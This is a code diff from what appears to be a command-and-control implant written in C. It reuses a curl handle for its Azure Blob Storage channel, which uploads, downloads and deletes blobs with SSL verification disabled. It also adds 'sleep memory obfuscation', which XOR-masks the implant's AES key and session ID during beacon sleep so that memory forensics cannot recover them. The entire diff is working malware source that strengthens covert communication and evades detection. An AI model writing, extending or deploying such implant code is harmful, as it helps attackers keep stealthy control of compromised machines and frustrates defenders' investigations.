@@ -119,6 +119,26 @@ extern void nax_bof_sdk_init(void);
 extern void nax_async_drain(void (*cb)(uint32_t, uint8_t, const char *, uint32_t, void *), void *user_data);
 extern void nax_rvvm_async_drain(void (*cb)(uint32_t, uint8_t, const char *, uint32_t, void *), void *user_data);
 
+/* ===== persistent curl handle — avoids thread churn ===== */
+static CURL *g_curl_persistent = NULL;
+
+static CURL *graph_get_curl(void)
+{
+    if (!g_curl_persistent)
+        g_curl_persistent = curl_easy_init();
+    if (g_curl_persistent)
+        curl_easy_reset(g_curl_persistent);
+    return g_curl_persistent;
+}
+
+static void graph_curl_fail(void)
+{
+    if (g_curl_persistent) {
+        curl_easy_cleanup(g_curl_persistent);
+        g_curl_persistent = NULL;
+    }
+}
+
 /* ===== base64 encode ===== */
 static const char b64_table[] =
     "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
@@ -221,7 +241,7 @@ static int blob_upload(const char *container, const char *sas_token,
     DBG("blob_upload: url=https://%s.blob.core.windows.net/%s/%s?<sas>",
         _acct, container, filename);
 
-    CURL *curl = curl_easy_init();
+    CURL *curl = graph_get_curl();
     if (!curl) return -1;
 
     struct curl_slist *headers = NULL;
@@ -242,11 +262,12 @@ static int blob_upload(const char *container, const char *sas_token,
     CURLcode rc = curl_easy_perform(curl);
     if (rc == CURLE_OK)
         curl_easy_getinfo(curl, CURLINFO_RESPONSE_CODE, &status);
-    else
+    else {
         DBG("blob_upload: curl error %d: %s", (int)rc, curl_easy_strerror(rc));
+        graph_curl_fail();
+    }
 
     curl_slist_free_all(headers);
-    curl_easy_cleanup(curl);
     int result = (rc == CURLE_OK && (status == 200 || status == 201)) ? 0 : -1;
     DBG("blob_upload: %s -> rc=%d http=%ld result=%d", filename, (int)rc, status, result);
     return result;
@@ -262,7 +283,7 @@ static uint8_t *blob_download(const char *container, const char *sas_token,
              "https://%s.blob.core.windows.net/%s/%s?%s",
              _acct_dl, container, filename, sas_token);
 
-    CURL *curl = curl_easy_init();
+    CURL *curl = graph_get_curl();
     if (!curl) return NULL;
 
     CurlBuf buf = {0};
@@ -282,9 +303,10 @@ static uint8_t *blob_download(const char *container, const char *sas_token,
     CURLcode rc = curl_easy_perform(curl);
     if (rc == CURLE_OK)
         curl_easy_getinfo(curl, CURLINFO_RESPONSE_CODE, &status);
+    else
+        graph_curl_fail();
 
     curl_slist_free_all(headers);
-    curl_easy_cleanup(curl);
 
     if (rc != CURLE_OK || status != 200) {
         DBG("blob_download: %s -> rc=%d http=%ld NOT FOUND", filename, (int)rc, status);
@@ -304,7 +326,7 @@ static int blob_delete(const char *container, const char *sas_token, const char 
              "https://%s.blob.core.windows.net/%s/%s?%s",
              _acct_del, container, filename, sas_token);
 
-    CURL *curl = curl_easy_init();
+    CURL *curl = graph_get_curl();
     if (!curl) return -1;
 
     struct curl_slist *headers = NULL;
@@ -319,14 +341,17 @@ static int blob_delete(const char *container, const char *sas_token, const char 
     curl_easy_setopt(curl, CURLOPT_USERAGENT, _ua_del);
     curl_easy_setopt(curl, CURLOPT_SSL_VERIFYPEER, 0L);
     curl_easy_setopt(curl, CURLOPT_TIMEOUT, 30L);
+    CurlBuf discard = {0};
     curl_easy_setopt(curl, CURLOPT_WRITEFUNCTION, curl_write_cb);
-    curl_easy_setopt(curl, CURLOPT_WRITEDATA, &(CurlBuf){0});
+    curl_easy_setopt(curl, CURLOPT_WRITEDATA, &discard);
     CURLcode rc = curl_easy_perform(curl);
     if (rc == CURLE_OK)
         curl_easy_getinfo(curl, CURLINFO_RESPONSE_CODE, &status);
+    else
+        graph_curl_fail();
 
     curl_slist_free_all(headers);
-    curl_easy_cleanup(curl);
+    free(discard.data);
     return 0;
 }
 
@@ -634,10 +659,123 @@ void nax_graph_main(NaxAgent *a)
         /* ── Heartbeat loop ── */
         DBG("entering heartbeat loop");
         while (a->running) {
-            /* Sleep */
+            /* Sleep with memory obfuscation */
             if (!a->tunnel_head) {
                 uint32_t slp = effective_sleep_ms(a);
-                if (slp > 0) sleep_ms(slp);
+                if (slp > 0) {
+                    DBG("sleeping %u ms (configured=%u jitter=%u%%)",
+                        slp, a->cfg.sleep_ms, a->cfg.jitter_pct);
+
+                    /* Sleep memory obfuscation
+                     * XOR sensitive fields (aes_key, session_uid) with an
+                     * ephemeral key from /dev/urandom.  The key is stored
+                     * scrambled in a static buffer during nanosleep so a
+                     * memory dump cannot recover plaintext secrets.
+                     * Zero syscalls for key storage. */
+
+                    #ifndef NAX_OBF_KEY_LEN
+                    #define NAX_OBF_KEY_LEN 64u
+                    #endif
+
+                    static uint8_t  g_obf_store[NAX_OBF_KEY_LEN];
+                    static uint64_t g_obf_scramble;
+
+                    uint8_t obf_key[NAX_OBF_KEY_LEN];
+                    int obf_ok = 0;
+
+                    FILE *uf = fopen("/dev/urandom", "rb");
+                    if (uf) {
+                        fread(obf_key, 1, NAX_OBF_KEY_LEN, uf);
+                        fclose(uf);
+                        obf_ok = 1;
+
+#ifdef NAX_DEBUG
+                        {
+                            char hex[NAX_AES_KEY_SIZE * 2 + 1];
+                            for (uint32_t i = 0; i < NAX_AES_KEY_SIZE; i++)
+                                snprintf(hex + i*2, 3, "%02x", a->cfg.aes_key[i]);
+                            DBG("[obf-encrypt] aes_key before: %s", hex);
+                        }
+#endif
+
+                        /* XOR aes_key */
+                        volatile uint8_t *kp = (volatile uint8_t *)a->cfg.aes_key;
+                        for (uint32_t i = 0; i < NAX_AES_KEY_SIZE; i++)
+                            kp[i] ^= obf_key[i % NAX_OBF_KEY_LEN];
+
+                        /* XOR session_uid (16 bytes binary) */
+                        volatile uint8_t *up = (volatile uint8_t *)session_uid;
+                        for (uint32_t i = 0; i < 16; i++)
+                            up[i] ^= obf_key[(NAX_AES_KEY_SIZE + i) % NAX_OBF_KEY_LEN];
+
+#ifdef NAX_DEBUG
+                        {
+                            char hex[NAX_AES_KEY_SIZE * 2 + 1];
+                            for (uint32_t i = 0; i < NAX_AES_KEY_SIZE; i++)
+                                snprintf(hex + i*2, 3, "%02x", a->cfg.aes_key[i]);
+                            DBG("[obf-encrypt] aes_key after (obfuscated): %s", hex);
+                        }
+#endif
+
+                        /* Store obf key scrambled in static buffer */
+                        {
+                            volatile uint8_t stack_canary;
+                            g_obf_scramble = (uint64_t)(uintptr_t)&stack_canary
+                                           ^ ((uint64_t)time(NULL) * 6364136223846793005ULL + 1);
+                            uint8_t *sc = (uint8_t *)&g_obf_scramble;
+                            for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++)
+                                g_obf_store[i] = obf_key[i] ^ sc[i % sizeof(g_obf_scramble)];
+                        }
+
+                        /* Zero plaintext key on stack */
+                        volatile uint8_t *zp = (volatile uint8_t *)obf_key;
+                        for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++) zp[i] = 0;
+                    }
+
+                    sleep_ms(slp);
+
+                    if (obf_ok) {
+                        /* Recover obf key from scrambled store */
+                        uint8_t restore_key[NAX_OBF_KEY_LEN];
+                        {
+                            uint8_t *sc = (uint8_t *)&g_obf_scramble;
+                            for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++)
+                                restore_key[i] = g_obf_store[i] ^ sc[i % sizeof(g_obf_scramble)];
+                        }
+
+                        /* Wipe store and scramble immediately */
+                        {
+                            volatile uint8_t *zs = (volatile uint8_t *)g_obf_store;
+                            for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++) zs[i] = 0;
+                            volatile uint64_t *zq = (volatile uint64_t *)&g_obf_scramble;
+                            *zq = 0;
+                        }
+
+                        /* Restore aes_key */
+                        volatile uint8_t *kp = (volatile uint8_t *)a->cfg.aes_key;
+                        for (uint32_t i = 0; i < NAX_AES_KEY_SIZE; i++)
+                            kp[i] ^= restore_key[i % NAX_OBF_KEY_LEN];
+
+                        /* Restore session_uid */
+                        volatile uint8_t *up = (volatile uint8_t *)session_uid;
+                        for (uint32_t i = 0; i < 16; i++)
+                            up[i] ^= restore_key[(NAX_AES_KEY_SIZE + i) % NAX_OBF_KEY_LEN];
+
+#ifdef NAX_DEBUG
+                        {
+                            char hex[NAX_AES_KEY_SIZE * 2 + 1];
+                            for (uint32_t i = 0; i < NAX_AES_KEY_SIZE; i++)
+                                snprintf(hex + i*2, 3, "%02x", a->cfg.aes_key[i]);
+                            DBG("[obf-decrypt] aes_key after restore: %s", hex);
+                        }
+#endif
+
+                        /* Zero restore key */
+                        volatile uint8_t *zp = (volatile uint8_t *)restore_key;
+                        for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++) zp[i] = 0;
+                    }
+                    DBG("sleep done");
+                }
             }
 
             nax_opsec_heartbeat();
@@ -845,6 +983,10 @@ void nax_graph_main(NaxAgent *a)
         }
     }
 
+    if (g_curl_persistent) {
+        curl_easy_cleanup(g_curl_persistent);
+        g_curl_persistent = NULL;
+    }
     curl_global_cleanup();
 }
 
